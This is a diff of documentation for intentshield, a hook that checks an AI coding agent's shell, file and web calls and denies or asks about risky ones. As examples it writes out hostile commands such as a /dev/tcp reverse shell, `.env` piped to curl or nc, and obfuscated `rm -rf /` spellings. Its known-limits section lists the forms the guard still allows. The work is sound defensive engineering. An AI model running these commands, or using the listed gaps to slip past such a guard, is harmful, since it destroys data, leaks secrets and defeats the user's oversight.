@@ -1,5 +1,7 @@
 # Built-in tool rules: what the hook denies and asks
 
+> Describes main; the PyPI release 0.4.7 differs: see [CHANGELOG.md#unreleased](../CHANGELOG.md#unreleased).
+
 By default the hooks check MCP calls only. `intentshield install <harness> --builtin-tools` also sends the harness's own shell,
 file and web tools to the hook (the per-harness table is in [layers.md](layers.md#what-each-harness-lets-the-guard-do)). Run the
 command again to change it, and install without the flag to go back.
@@ -34,12 +36,19 @@ The session rules apply to a shell command, fetch or file access:
 - A command or fetch asks when it carries a value seen earlier in the session in a file that holds secrets (`.env`, `.netrc`,
   `.pgpass`, a credentials file, any file with a private key in it) to a host you did not name. They are remembered as
   salted hashes (`hooks.db` also keeps addresses seen in results: [SECURITY.md](../SECURITY.md)). A value counts when its name says so (`DB_PASSWORD`, not `TOKEN_EXPIRY` or `PUBLIC_KEY`) or when it looks random; a
-  value under 8 characters or one ordinary word is not remembered. `--review never` drops this ask.
+  value under 8 characters or one ordinary word is not remembered. Lines printed by `grep -n`, `grep -H`, `rg` or a diff count too.
+  The first 200,000 characters of a call are compared, and a longer call to such a host asks. `--review never` drops this ask.
 - A command asks when it sends data (upload flags, POST, stdin into a network tool, `scp` or `rsync` push, `git push`) to an address
   that came only from a tool output, or pipes a script fetched from one into a shell.
 - A command asks when it reads secrets (`.env`, `~/.ssh`, `.aws/credentials`, `printenv` piped on) and sends data out, unless the user
   named the destination. A secret held in an environment variable and written into a request is not read (see
   [what is not read](#what-is-not-read)).
+- A command that holds a credential you did not give asks when it names an address. One form does not, while no result of the session
+  was flagged: a database client that is given a password for `localhost`, `127.0.0.1` or `[::1]` and nothing that could send it on
+  (`psql postgres://dev:PASSWORD@localhost/app -c 'select 1' | head`). The clients are `psql`, `pgcli`, `pg_isready`, `pg_dump`,
+  `mongosh` and `redis-cli`, with the few options listed in `shell/plain.py`. A host option, a script file, a variable, a redirect
+  to a file or another program on the line still asks. (`DATABASE_URL=postgres://... npm test` names no address to the reader and
+  never asked.)
 - Pages, search results and the output of `curl`, `gh` or other remote commands flag the session; the user's own files and local
   command output only warn (the rules fire on ordinary auth code and LLM prompts).
 - One difference between the tools: in a session where an output tried to instruct the agent, `curl` to a host the user did not
@@ -116,7 +125,7 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
 | Hook bypass: `--no-verify`, `git commit -n`, setting `core.hooksPath` | ask | The hooks are a check the user set up. Reading or unsetting `core.hooksPath` does not ask. |
 | `git config core.fsmonitor PROGRAM` (a value that is not `true` or `false`) | ask | Git runs the program on every `git status`. `git config core.fsmonitor true` and a read do not ask. The other settings that name a program (`core.sshCommand`, `core.pager`, `core.editor`, `credential.helper`, `diff.external`, `alias.x '!...'`) are not read; see the known limits. |
 | The same bypass through the environment: `GIT_CONFIG_KEY_0=core.hooksPath`, `GIT_CONFIG_PARAMETERS`, `export HUSKY=0; git commit` | ask | Same reason. |
-| `git reset --hard`, `git restore .`, `git clean -f` | ask | They discard work. `git clean -n` deletes nothing and does not ask. |
+| `git reset --hard`, `git restore .`, `git clean -f`, `git stash drop`, `git stash clear`, `git worktree remove --force` | ask | They discard work. `git clean -n` deletes nothing and does not ask. |
 | `git checkout -f`, `git checkout --force`, `git switch -f`, `git switch --discard-changes` | ask | They throw away uncommitted changes. |
 
 ### Credentials: reading
@@ -163,6 +172,8 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
 | `.env` piped to a program that sends it out: `cat .env \| curl -d @- HOST`, `cat .env \| nc HOST 80` | ask | The same data leaves the machine, but the pipe is judged by the read of `.env`, which asks. A key or a cloud credential piped the same way is a deny. The two spellings differ; see below the table. |
 | An `.env` or similar file that holds secrets sent out as a file | ask | Likely secrets. |
 | An upload of a file (`curl -d @data.json`, `aws s3 cp`) to a host the user did not name | ask | The data may leave the machine. |
+| Another `gsutil` or `rclone` command that names a remote the user did not (`rclone size r:`) | ask | It may change or send something there. |
+| `gsutil ls`, `gsutil cat` or `rclone ls` whose output is only shown, or goes through filters such as `head`, `grep`, `sort` or `jq` | allow | It only reads. The whole line must be of that shape: a file it is saved to, a variable, a loop or group, a second line or any other program still asks. |
 | A reverse shell: `bash -i >& /dev/tcp/...`, or a shell that reads from a socket opened with `exec 3<>/dev/tcp/HOST/PORT` | deny | A remote party gets a shell. The `exec` form is a deny when something reads the socket (a `while read` loop, a shell, `eval`, `<&3` or `$line`). |
 | A raw socket to another machine (`exec 3<>/dev/tcp/10.0.0.1/80`) that nothing reads | ask | It may be a port probe. One to localhost is allowed. |
 
@@ -195,6 +206,8 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
 
 ## What the parser reads
 
+### Commands, variables and groups
+
 - A command inside a one-line control structure (`if ...; then X; fi`, `for ...; do X; done`, `while`, `{ X; }`, `! X`, `time`, a
   one-line function body) is read like the same command alone.
 - Inside one command line it follows `cd`, `pushd` and `popd` (`cd ~ && rm -rf Documents` deletes the home directory's
@@ -202,6 +215,21 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
   brace lists (`rm -rf {/,}`, `{rm,-rf,/}`). The directory a `cd` went to is not known across two calls. `$'...'` is decoded
   where the shell reads it as one word, also in the text given to `bash -c`, `bash -lc`, `sh -c` or `eval`, so `rm -rf $'\x2f'`
   gets one verdict in every shape. `$"..."` is read as `"..."` (`rm -rf $"/"` is `rm -rf /`). `sh` is read as bash reads it.
+- A variable set to a value that holds `$HOME` is followed as `~` is (`f=$HOME/.ssh/id_rsa; cat $f`); one set from a command
+  (`x=$(echo ~/.ssh/id_rsa); cat $x`) or from the environment is not.
+- A parenthesis that is a word of its own (`\(`, `'('`) is read as the shell's own, because many programs hand their words to a
+  shell; `echo \( rm -rf / \)` is therefore a deny. A command with a `find` in it is also read with the parenthesis as an argument,
+  so `find / \( -type f \) -delete` is one command, and the stricter of the two verdicts counts.
+- A `;` that is a word of its own (`\;`, `';'`) is an argument, not the end of the command, so `find / -exec echo {} \; -delete`
+  is read to the end and `echo a \; rm -rf /` is an `echo` with five arguments. It still ends a command where the program joins its words
+  with spaces and hands them to a shell: `watch`, `watchexec`, `parallel`, `firejail`, `ssh host ...`, `eval`, and the
+  remote-shell clients `autossh`, `rsh`, `rexec`, `plink`, `mosh`, `tsh ssh` and `gcloud compute ssh`
+  (`watch echo a \; rm -rf /` is a deny). The other words of those clients are not read: `rsh host rm -rf /` is allowed. `sudo -s` and `sudo -i` escape it, so it stays a word there.
+- The words a plain `read NAME` is given by `echo`, `printf` or a here-string are the values of its variable
+  (`echo ~/.ssh/id_rsa | while read f; do cat "$f"; done` is `cat ~/.ssh/id_rsa`).
+
+### Here-documents and quotes
+
 - The body of a here-document is the text of a file or of a program's input, not commands, also inside `bash -c`, `bash -lc` or
   `sh -c` (how Codex CLI sends every command): `bash -lc "cat > NOTES.md <<'EOF' ... EOF"` gets the verdict of the same command
   alone. A body that a shell runs (`bash <<'EOF'`) is read as commands. A `<<` inside quotes or after `#` does not start a
@@ -222,16 +250,35 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
 - A quoted string with more than one line that a shell is given (`bash -lc '# note` and the command on the next line) is read
   line by line, as that shell reads it: a comment line at its top ends at its newline and does not change the verdict of the
   lines after it.
-- A variable set to a value that holds `$HOME` is followed as `~` is (`f=$HOME/.ssh/id_rsa; cat $f`); one set from a command
-  (`x=$(echo ~/.ssh/id_rsa); cat $x`) or from the environment is not.
-- A parenthesis that is a word of its own (`\(`, `'('`) is read as the shell's own, because many programs hand their words to a
-  shell; `echo \( rm -rf / \)` is therefore a deny. A command with a `find` in it is also read with the parenthesis as an argument,
-  so `find / \( -type f \) -delete` is one command, and the stricter of the two verdicts counts.
-- A `;` that is a word of its own (`\;`, `';'`) is an argument, not the end of the command, so `find / -exec echo {} \; -delete`
-  is read to the end and `echo a \; rm -rf /` is an `echo` with five arguments. It still ends a command where the program joins its words
-  with spaces and hands them to a shell: `watch`, `watchexec`, `parallel`, `firejail`, `ssh host ...`, `eval`, and the
-  remote-shell clients `autossh`, `rsh`, `rexec`, `plink`, `mosh`, `tsh ssh` and `gcloud compute ssh`
-  (`watch echo a \; rm -rf /` is a deny). The other words of those clients are not read: `rsh host rm -rf /` is allowed. `sudo -s` and `sudo -i` escape it, so it stays a word there.
+- A `$(...)`, a backtick pair or a `${...}` expansion inside double quotes has quotes of its own: `echo "$(echo "'")"` and
+  `echo "${x:-"'"}"` are each one string, and what
+  follows it on the line or on the next is a command. Eight levels are followed. This reader does not know every construct
+  a substitution can hold, so when the string would end somewhere else read plainly (at the next `"`), the command is read
+  both ways and the stricter verdict counts.
+
+### Spellings of the same command
+
+- Spellings the shell reads as nothing are read as nothing: a line continuation (`rm \` and a new line before `-rf /`), a tab, a
+  form feed or vertical tab, `${IFS}` for a space, empty quotes or a backslash inside a word (`r''m`, `\rm`), a comment after the
+  command, `$@` or `$()` or `${X:-}` (empty where they stand), a default that is spelled out (`${RM:-rm} -rf /` is `rm -rf /`), NUL
+  bytes (bash ignores them in a script), and a long option cut short the way the program accepts it (`git push --del origin main`,
+  `git reset --har`, `rm --rec --fo ~`, `chmod --rec 000 /etc`, `sudo --us root rm -rf /`).
+  - A backslash that ends the command is dropped as the shell drops it (`rm -rf /\` is `rm -rf /`).
+  - A comment ends at its newline, also when it ends in a backslash, and `$IFS` before `#` does not start one. A `;`, `&` or `|`
+    inside a comment still starts a command (`echo hi # note; rm -rf /` is a deny), with the comment's quotes taken as text,
+    which is stricter than the shell.
+- A `$(...)` inside a word does not end the command (`rm -rf $(pwd) /`), and neither does `$((...))` nor a process substitution
+  (`rm -rf $((1)) ~`, `cat <(echo hi) ~/.ssh/id_rsa`). A number before a redirect is an argument unless it is written against the
+  operator (`timeout 5 >/dev/null rm -rf ~` is `rm -rf ~`; `2>` is a descriptor), and `<>` is both a read and a write.
+- A shell's own options may stand after `-c`: in `bash -c -x 'CODE'`, `sh -c -- 'CODE'` and `bash -c -o pipefail 'CODE'` the
+  code is the first word that is no option, also where another program starts the shell (`find ~ -exec bash -c -x 'CODE' \;`).
+  `eval -- CODE` is `eval CODE`, `fish --command` and `fish -C` are read as `-c` is,
+  and `ssh HOST -- COMMAND` as `ssh HOST COMMAND`. A shell with only options (`bash -o pipefail`, `bash +H`) reads its input.
+- `NAME=value`, `NAME+=value` and `NAME[i]=value` before a command are assignments, so `X+=1 rm -rf ~` is `rm -rf ~`, and
+  `coproc NAME { rm -rf ~; }` is read as the group it runs.
+
+### Paths, links, globs and the home directory
+
 - A relative path starts from the working directory of the call: the event's `cwd`, or for a shell call the
   `workdir` (Codex CLI) or `dir_path` (Gemini CLI) it names. So `cat etc/shadow` from `/`, `rm -rf ../../usr` from `/tmp/proj` and
   `rm -rf ../../..` from a project three levels below `/` get the verdict of the absolute path. An event with no absolute directory
@@ -246,6 +293,29 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
   - **Not resolved:** a path inside code given to an interpreter with `-c` or `-e` (`python3 -c "open('shadow')"`,
     `perl -e`, `node -e`: the text is read as written, and an interpreter's code is not understood), a path inside a script file (the
     file is never read), and a directory that an earlier call changed.
+- A path is normalised before any rule reads it, in every rule that reads one: the key, startup-file, destroy-list,
+  system-path and guard-file rules, the file tools and the path arguments of an MCP tool. `.` segments, repeated slashes and a
+  trailing slash go, and `..` is resolved, also above the home directory: `~/../x/.ssh/id_rsa` and `$HOME/../x/.aws/credentials`
+  (`x` the user) are the key and the credential file.
+- A symbolic link is followed for a path that exists on disk: the real path is read as well as the text, and the stricter verdict
+  counts, in the shell rules, the file tools and `apply_patch`.
+  - For a glob, or a file that is not there yet, the real path of the directory before the glob is read.
+  - A path that only passes through `/tmp`, `/var`, `/etc` (links into `/private` on macOS) or a home behind a link keeps its
+    verdict. `rm`, `unlink`, `rmdir`, `mv` and `ln` act on a link itself: `rm -rf h` is allowed, and `rm -rf h/` is read as the
+    directory.
+  - A link made by an earlier command line is followed once it exists. One made earlier on the same line does not exist yet when
+    the line is read (`ln -s ~ h && cat h/x` is covered by the ask on the `ln`).
+- The home directory is `~`, `~name`, `$HOME`, `/Users/<name>`, `/home/<name>`, `/root` and `/var/root`, and the
+  home of the running user wherever it lies: the `HOME` and `USERPROFILE` of the hook, the home of the user it runs as, the same of
+  an `env` the event carries, and the folder that holds `.claude`, `.codex`, `.gemini` or `.cursor` when the transcript lies in one
+  (`/mnt/c/Users/x`, `/workspace`). Their parent (`/data/home`) is protected like `/Users`; `/`, `/tmp` and system directories are never
+  taken for a home.
+- A glob made of glob characters alone at the root or home (`/[a-z]*`, `/?`) is read as everything in it, and
+  `echo / | xargs rm -rf` is read as `rm -rf /`.
+- A glob with a partial name (`/us*`, `~/Doc*`, `/[u]sr`, `~/.s*`, `$HOME/Doc*`) that begins at `/`, `~` or `$HOME` is matched part by part against the protected paths (the roots, the system directories, the folders of the home, the home itself). When one matches, `rm -r`, `mv`, `find -delete`, `rsync --delete` and `tar --remove-files` give it the verdict of that path. A relative glob is a glob in the project and is not read, except after a `cd` to the home (`cd ~ && rm -rf Doc*`). `~/D*` also matches folders of that name that are not the system's, and is denied.
+
+### What counts as a write
+
 - A command that writes a file is read as a write in each of these forms:
   - A redirect (`>`, `>>`, `&>`, `&>>`), `tee`, `truncate`, `dd of=` (also `dcfldd`, `dc3dd`); the destination of `cp`, `mv`, `install`, `ln`, `rsync` and `scp` (a
     local one; also `-t DIR` and `--target-directory=DIR`, which count the file each source's name makes in `DIR`).
@@ -260,6 +330,9 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
     an in-place edit, an editor, `tee`, `dd` and its variants, `tar`, a `find` that runs a command, and `cp -t` onto the directory
     that holds the key. The tests run every form against each of those paths, in full and relative from the directory that holds the file.
   - Not read, because it is code: a file written by `sed 'w file'`, by an `awk` or `perl` program, by `python3 -c` or by a script.
+
+### Programs that run programs
+
 - The program behind a **wrapper** is the command that is judged, so a deny keeps its verdict in front of any of them. The list
   below has about 90 programs.
   - The wrappers are the programs that run another program, read from the manual pages of coreutils (`env`, `nice`, `nohup`,
@@ -299,55 +372,18 @@ row reads it (see [what the parser reads](#what-the-parser-reads)).
   - Container and cluster wrappers (`docker run`, `docker exec`, `kubectl exec`) are not read: what they run does not run on this
     machine. (The opt-in [infrastructure and database rules](#the-infrastructure-and-database-rules) do read them.) Neither is
     any other program that runs a command and is not in the list, such as `hyperfine 'cmd'`.
-- Spellings the shell reads as nothing are read as nothing: a line continuation (`rm \` and a new line before `-rf /`), a tab, a
-  form feed or vertical tab, `${IFS}` for a space, empty quotes or a backslash inside a word (`r''m`, `\rm`), a comment after the
-  command, `$@` or `$()` or `${X:-}` (empty where they stand), a default that is spelled out (`${RM:-rm} -rf /` is `rm -rf /`), NUL
-  bytes (bash ignores them in a script), and a long option cut short the way the program accepts it (`git push --del origin main`,
-  `git reset --har`, `rm --rec --fo ~`, `chmod --rec 000 /etc`, `sudo --us root rm -rf /`).
-  - A backslash that ends the command is dropped as the shell drops it (`rm -rf /\` is `rm -rf /`).
-  - A comment ends at its newline, also when it ends in a backslash, and `$IFS` before `#` does not start one. A `;`, `&` or `|`
-    inside a comment still starts a command (`echo hi # note; rm -rf /` is a deny), with the comment's quotes taken as text,
-    which is stricter than the shell.
-- A path is normalised before any rule reads it, in every rule that reads one: the key, startup-file, destroy-list,
-  system-path and guard-file rules, the file tools and the path arguments of an MCP tool. `.` segments, repeated slashes and a
-  trailing slash go, and `..` is resolved, also above the home directory: `~/../x/.ssh/id_rsa` and `$HOME/../x/.aws/credentials`
-  (`x` the user) are the key and the credential file.
-- A symbolic link is followed for a path that exists on disk: the real path is read as well as the text, and the stricter verdict
-  counts, in the shell rules, the file tools and `apply_patch`.
-  - For a glob, or a file that is not there yet, the real path of the directory before the glob is read.
-  - A path that only passes through `/tmp`, `/var`, `/etc` (links into `/private` on macOS) or a home behind a link keeps its
-    verdict. `rm`, `unlink`, `rmdir`, `mv` and `ln` act on a link itself: `rm -rf h` is allowed, and `rm -rf h/` is read as the
-    directory.
-  - A link made by an earlier command line is followed once it exists. One made earlier on the same line does not exist yet when
-    the line is read (`ln -s ~ h && cat h/x` is covered by the ask on the `ln`).
-- The home directory is `~`, `~name`, `$HOME`, `/Users/<name>`, `/home/<name>`, `/root` and `/var/root`, and the
-  home of the running user wherever it lies: the `HOME` and `USERPROFILE` of the hook, the home of the user it runs as, the same of
-  an `env` the event carries, and the folder that holds `.claude`, `.codex`, `.gemini` or `.cursor` when the transcript lies in one
-  (`/mnt/c/Users/x`, `/workspace`). Their parent (`/data/home`) is protected like `/Users`; `/`, `/tmp` and system directories are never
-  taken for a home.
-- A `$(...)` inside a word does not end the command (`rm -rf $(pwd) /`), and neither does `$((...))` nor a process substitution
-  (`rm -rf $((1)) ~`, `cat <(echo hi) ~/.ssh/id_rsa`). A number before a redirect is an argument unless it is written against the
-  operator (`timeout 5 >/dev/null rm -rf ~` is `rm -rf ~`; `2>` is a descriptor), and `<>` is both a read and a write.
-- A glob made of glob characters alone at the root or home (`/[a-z]*`, `/?`) is read as everything in it, and
-  `echo / | xargs rm -rf` is read as `rm -rf /`.
 - Text that a shell runs is read as a command wherever the command line says it: the string of `bash -c`, a here-string or
   here-document fed to a shell, what `echo` or `printf` pipes into one, a shell that reads its input by name (`bash /dev/stdin`,
   `. /dev/stdin`, `bash <(echo ...)`), and what `trap`, `alias`, `PS4`, `PROMPT_COMMAND` (also after `export` or `declare`, and
   with `+=`) and `-o ProxyCommand=` of `ssh`, `scp`, `sftp` and `autossh` hold, and the command line in `mosh --ssh=`.
-- A shell's own options may stand after `-c`: in `bash -c -x 'CODE'`, `sh -c -- 'CODE'` and `bash -c -o pipefail 'CODE'` the
-  code is the first word that is no option, also where another program starts the shell (`find ~ -exec bash -c -x 'CODE' \;`).
-  `eval -- CODE` is `eval CODE`, `fish --command` and `fish -C` are read as `-c` is,
-  and `ssh HOST -- COMMAND` as `ssh HOST COMMAND`. A shell with only options (`bash -o pipefail`, `bash +H`) reads its input.
-- `NAME=value`, `NAME+=value` and `NAME[i]=value` before a command are assignments, so `X+=1 rm -rf ~` is `rm -rf ~`, and
-  `coproc NAME { rm -rf ~; }` is read as the group it runs.
-- A `$(...)`, a backtick pair or a `${...}` expansion inside double quotes has quotes of its own: `echo "$(echo "'")"` and
-  `echo "${x:-"'"}"` are each one string, and what
-  follows it on the line or on the next is a command. Eight levels are followed. This reader does not know every construct
-  a substitution can hold, so when the string would end somewhere else read plainly (at the next `"`), the command is read
-  both ways and the stricter verdict counts.
-- The words a plain `read NAME` is given by `echo`, `printf` or a here-string are the values of its variable
-  (`echo ~/.ssh/id_rsa | while read f; do cat "$f"; done` is `cat ~/.ssh/id_rsa`).
-- A glob with a partial name (`/us*`, `~/Doc*`, `/[u]sr`, `~/.s*`, `$HOME/Doc*`) that begins at `/`, `~` or `$HOME` is matched part by part against the protected paths (the roots, the system directories, the folders of the home, the home itself). When one matches, `rm -r`, `mv`, `find -delete`, `rsync --delete` and `tar --remove-files` give it the verdict of that path. A relative glob is a glob in the project and is not read, except after a `cd` to the home (`cd ~ && rm -rf Doc*`). `~/D*` also matches folders of that name that are not the system's, and is denied.
+- Text that `echo`, `printf` or a here-string sends to a shell through `cat` or `tee` is read as sent straight to it
+  (`echo 'rm -rf ~' | tee log | sh` is a deny). `echo WORDS | xargs sudo` (or `env`, `nohup`, `timeout 5`) is read as `sudo WORDS`;
+  `xargs` alone prints the words and is allowed.
+- A function on the same command line that runs its arguments (`run() { "$@"; }`, also after a `shift`, a keyword such as `until`, or
+  `sudo` and `timeout`) is read as a wrapper: `run rm -rf ~` is a deny. The body of `for x do ...; done` is read as that of `for x; do` is.
+
+### Searches, and secrets in a pipe
+
 - A `find` that deletes only the files it names (`find ~ -name .DS_Store -delete`, `find ~ -name '*.pyc' -delete`) is read like `rm`
   of those files and allowed under the home directory; asked at a system directory. With only an age, a size, `-empty` or an owner as the test it
   asks at a folder of the home directory and denies at `~`, a root or a system directory.
@@ -468,6 +504,7 @@ What each program is asked about:
 | `docker`, `podman`, `nerdctl`, `docker-compose`, `podman-compose` | `system prune` with `-a`, `--all` or `--volumes`, `volume prune`, `volume rm`, `container prune`, `compose down --volumes`, `rm --force` of the containers a listing names (`docker rm -f $(docker ps -aq)`) | none |
 | `aws` | an operation that starts with `delete-`, `terminate-`, `purge-` or `destroy-`; `s3 rm`, `s3 rb`, `s3 sync --delete`; `kms schedule-key-deletion`, `kms disable-key` | `s3 rb --force`; `s3 rm --recursive` of a whole bucket with no `--exclude`; `rds delete-db-instance` or `delete-db-cluster` with `--skip-final-snapshot`; `cloudformation delete-stack`; `dynamodb delete-table`; `eks delete-cluster`; `secretsmanager delete-secret --force-delete-without-recovery` |
 | `gcloud`, `gsutil`, `bq` | a `gcloud` command with `delete` or `destroy`; `gcloud storage rm`; `gsutil rm`, `gsutil rb`; `bq rm` | `gcloud projects delete`, `sql instances delete`, `container clusters delete`; a recursive or `**` removal of a whole bucket; `bq rm -r -f` |
+| `rclone` | `purge`, `delete`, `deletefile`, `rmdir`, `rmdirs`, `cleanup`, not as a dry run | none |
 | `az` | a command with `delete` or `purge` | `group delete --yes` |
 | `doctl`, `fly`, `flyctl`, `pscale`, `neonctl`, `hcloud`, `linode-cli`, `scw`, `civo`, `vultr-cli`, `exo` | a command with `delete` or `destroy` | none |
 | `heroku`, `firebase`, `netlify` | a `topic:destroy`, `:delete`, `:remove`, `:reset`, `:wipe` or `:clear` command | `heroku apps:destroy` or `pg:reset` with `--confirm` (`-c`) |
@@ -522,8 +559,11 @@ What these rules do not see: a script, a `Makefile` target or an `npm run` scrip
 (`psql -f`, `psql < dump.sql`) or in a migration; a shell started inside a container (`kubectl exec POD -- bash -c '...'`); a
 command given in words to a remote shell other than `ssh` (`autossh HOST '...'`, `mosh`, `gcloud compute ssh --command`), and
 a script given to `ssh HOST` on its input with no command; a deletion made by code or by a request (`boto3`, `curl -X DELETE`); a command line that is not
-in the table (`ansible -m shell`, `aws s3 mv`); and which account, project, cluster, Docker host or database the command will reach. They were written from the
-documented commands of each program and are not measured against a benchmark, so no detection figure is claimed for them.
+in the table (`ansible -m shell`, `aws s3 mv`); and which account, project, cluster, Docker host or database the command will reach.
+
+They were written from the
+documented commands of each program, so no detection figure is claimed for them. How often they ask about public projects'
+own commands, and deletions they missed there, is in [benchmarks.md](benchmarks.md#how-often-the-infrastructure-rules-ask).
 
 Nor do they see a statement that empties a table another way: `MERGE ... WHEN MATCHED THEN DELETE`, `INSERT OVERWRITE`, or a
 `WHERE` that is true for every row and is not a plain tautology (`WHERE id > 0`, `WHERE 1=1 OR x`).
@@ -650,8 +690,9 @@ verdict stricter:
 - `command` and `cmd` (and `script`, for a tool whose name says it runs one) as a shell command; a list of words is joined.
 - `path`, `paths`, `file`, `filename`, `file_path` and `filepath` as a file: a read, or a write when the tool's name says it
   writes, moves, copies, deletes, creates or edits. `source`, `destination`, `dest` and `target` are read the same way when the
-  value starts with `/` or `~`, and always with `--builtin-tools`. A tool whose name says it only lists or searches names
-  (`list`, `tree`, `info`, `exists`, `search`) has no path read.
+  value starts with `/` or `~`, and always with `--builtin-tools`. A tool with the word `list`, `tree`, `info`, `exists` or `search`
+  in its name, and not `read`, `cat` or `download`, only shows names and has no path read. The first 1,000 paths of a list are
+  read, and a longer list asks.
 - The path of a tool whose name says it deletes or moves (`delete`, `remove`, `move`, `rename`, `rmdir`, `trash`, `unlink`) is
   read as `rm -r` and `mv` read it. A root, home or system directory (`~`, `/`, `~/Documents`, `~/Doc*`) is a deny and a
   harness's hook settings directory an ask. The destination of a move is not read.
@@ -701,6 +742,8 @@ verdict stricter:
 
 Each of these was run against the current code with `intentshield.dangerous.assess_shell`.
 
+### Files that are read, written or searched
+
 - **Editors outside the list.** An editor that is not in the list under "what the parser reads" (`jed`, `gedit`, `kate`, `subl`)
   given a file is not read as a write: `jed /etc/sudoers` is allowed.
 - **A `find` that matches by name and acts on `{}`.** It is read for its root, not for the file it matches:
@@ -727,12 +770,24 @@ Each of these was run against the current code with `intentshield.dangerous.asse
 - **`chown` in a project under a temporary directory.** `/private/tmp`, `/var/folders` and `/var/tmp` count as system paths for
   `chown`: `chown -R me build` from a project there asks ("chown on the system path"). From `/tmp/proj` or a project in the home
   it is allowed.
+- **rm and find on an access file.** `rm` and `mv` of `authorized_keys`, `/etc/passwd` or `/etc/shadow` ask (the file is lost, not replaced). `find FILE -delete`, a redirect and the file tools deny. The verdicts differ by design, and `tests/test_dangerous_protected_targets.py` names each exception.
+- **Shell and database history.** `cat ~/.zsh_history`, `~/.bash_history` and `~/.psql_history` are allowed, although a history can hold
+  a password that was typed on a command line.
+
+### The guard's own files and settings that name a program
+
 - **Settings that name a program.** `git config core.sshCommand`, `core.pager`, `core.editor`, `credential.helper`, `diff.external`, `alias.NAME '!...'` and `git -c core.pager=...` are allowed: they are ordinary configuration, and `core.sshCommand 'ssh -i ~/.ssh/work_key'` is how a second key is used. Also allowed: `cat ~/.gem/credentials`, `cat ~/.m2/settings.xml`, a write over `~/.config/git/credentials`, `echo x > /dev/mem`, Windows `net user`.
 - **IntentShield's own records by a directory or a glob.** A read of the decision log or the allow list by name asks, but one
   that names only their directory or a glob does not: `cat ~/.intentshield/*`, `grep -r x ~/.intentshield`,
   `cp -r ~/.intentshield /tmp/x`, `tar cf x.tar ~/.intentshield`, and a Grep or search tool given that directory.
 - **The settings directory by another way.** `git rm -r .claude`, `cp -r template/.claude ~/`, `rsync -a template/ ~/.claude/` (without `--delete`), `ln -sfn x ~/.claude`, `find . -name settings.json -delete` from a project, a relative partial glob (`rm -rf .cl*`) and a name built at run time (`rm -rf $(echo .claude)`) are not read. Nor is `git checkout` or `git restore` of a settings file or of `.mcp.json`, which puts back the committed version, with or without the guard in it.
-- **rm and find on an access file.** `rm` and `mv` of `authorized_keys`, `/etc/passwd` or `/etc/shadow` ask (the file is lost, not replaced). `find FILE -delete`, a redirect and the file tools deny. The verdicts differ by design, and `tests/test_dangerous_protected_targets.py` names each exception.
+- **A `HOME` the hook cannot write to** (`/root` on macOS, where there is no such directory). With the session database
+  (`--db`, `INTENTSHIELD_HOOK_DB`) somewhere else, an ask stays an ask. With the default database under that `HOME` the database
+  cannot open, the hook exits 2 with "Read-only file system", and every call is refused. It fails closed, so the cost is a refused
+  call and not a missed check.
+
+### Kinds of command with no rule
+
 - **Infrastructure and database commands.** With `--no-infra-rules` no rule reads them, so they are allowed: `terraform destroy`,
   `terraform apply -destroy`, `docker system prune -af`, `docker volume prune -f`, `aws s3 rm s3://BUCKET --recursive`,
   `aws s3 rb s3://BUCKET --force`, `kubectl delete pod foo`, `kubectl delete namespace kube-system`,
@@ -745,6 +800,9 @@ Each of these was run against the current code with `intentshield.dangerous.asse
 - **Instance-metadata addresses.** `curl http://169.254.169.254/latest/meta-data/iam/security-credentials/` and
   `curl http://metadata.google.internal/computeMetadata/v1/ -H 'Metadata-Flavor: Google'` are allowed.
 - **Windows `cmd.exe` commands.** `del /s /q C:\Users\x`, `rd /s /q C:\` and `format C:` are allowed. PowerShell cmdlets are read (see above).
+
+### Commands built, passed on or fed when the line runs
+
 - **A listing piped into `xargs` or a loop.** The names that `ls`, `cat` or another program prints are not tied to the `xargs`
   or the `while read` loop that reads them, so `ls ~/.ssh/id_rsa | xargs cat` and
   `cat list.txt | while read f; do cat "$f"; done` are allowed. What `find` lists is read as `-exec` is
@@ -770,10 +828,9 @@ Each of these was run against the current code with `intentshield.dangerous.asse
 - **A here-document fed to `ssh`.** The body that `ssh host` reads on its input is not read: `ssh host <<'EOF'` with `rm -rf /` in
   the body is allowed, bare and inside `bash -lc`, while `ssh host rm -rf /` and `ssh host bash <<'EOF'` with that body are denies.
   `eval` of the same text is read like the bare command.
-- **A `HOME` the hook cannot write to** (`/root` on macOS, where there is no such directory). With the session database
-  (`--db`, `INTENTSHIELD_HOOK_DB`) somewhere else, an ask stays an ask. With the default database under that `HOME` the database
-  cannot open, the hook exits 2 with "Read-only file system", and every call is refused. It fails closed, so the cost is a refused
-  call and not a missed check.
+- **Text changed on its way to a shell.** `echo 'rm -rf ~' | grep rm | sh` is allowed, and so is any filter other than `cat`, `tee` and the
+  decoders. A function that names its arguments one by one (`f() { "$2" "$3"; }`) is not read as a wrapper.
+- **Other places that hold a command.** `mapfile -C 'CMD'` and `BASH_ENV=<(echo 'CMD') bash -c :` are allowed.
 
 ## What the study measured about these rules
 
